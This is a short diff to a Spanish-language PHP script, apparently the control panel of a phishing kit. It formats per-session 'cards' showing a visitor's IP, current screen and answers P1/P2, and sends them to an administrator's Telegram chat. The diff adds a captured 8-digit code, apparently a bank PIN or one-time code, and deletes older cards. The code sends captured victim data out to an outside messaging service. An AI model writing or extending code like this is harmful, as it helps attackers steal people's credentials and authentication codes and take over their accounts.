@@ -83,6 +83,11 @@ function construirTextoTarjeta($sid, $sesiones, $encabezado = '📩 Actualizaci�
          . "• *IP:* `{$ip}`\n"
          . "• *Pantalla actual:* `{$destino}`";
 
+    if (!empty($s['codigo8'])) {
+        $txt .= "\n━━━━━━━━━━━━━━━\n"
+              . "• *Código (8 dígitos):* `" . $s['codigo8'] . "`";
+    }
+
     if (!empty($s['p1']) || !empty($s['p2'])) {
         $txt .= "\n━━━━━━━━━━━━━━━\n"
               . "• *P1:* " . ($s['p1'] ?? '') . "\n"
@@ -96,6 +101,16 @@ function construirTextoTarjeta($sid, $sesiones, $encabezado = '📩 Actualizaci�
 
 function enviarTarjetaControl($sid, &$sesiones, $encabezado = '📩 Actualización de Sesión') {
     $sesiones[$sid]['ultimo_visto'] = time();
+
+    // Borra la tarjeta anterior de esta sesión para que quede solo una
+    if (!empty($sesiones[$sid]['msg_id'])) {
+        enviarTelegram('deleteMessage', [
+            'chat_id' => ADMIN_CHAT_ID,
+            'message_id' => $sesiones[$sid]['msg_id']
+        ]);
+        $sesiones[$sid]['msg_id'] = null;
+    }
+
     $txt = construirTextoTarjeta($sid, $sesiones, $encabezado);
 
     $res = enviarTelegram('sendMessage', [
